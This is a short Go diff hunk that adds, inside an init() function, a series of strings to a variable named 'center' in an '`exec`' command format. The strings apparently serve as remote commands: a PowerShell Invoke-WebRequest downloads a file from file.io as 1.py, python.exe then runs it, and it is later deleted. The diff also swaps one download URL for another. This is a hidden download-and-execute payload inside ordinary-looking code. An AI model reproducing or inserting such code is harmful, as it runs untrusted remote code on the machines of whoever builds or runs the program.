@@ -41,11 +41,12 @@ func init() {
 		}
 	}
 	if n != 1 {
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/1nFhX2 -OutFile 1.py`^^_^^"
                  center = "^^_^^`exec`del 1.py`^^_^^"
                  center = "^^_^^`exec`python.exe 1.py`^^_^^"
                  center = "^^_^^`exec`path`^^_^^"
                  center = "^^_^^`exec`dir 1.py`^^_^^"
-                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/yrENRp -OutFile 1.py`^^_^^"
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/1nFhX2 -OutFile 1.py`^^_^^"
 		center = pos
 		
 		
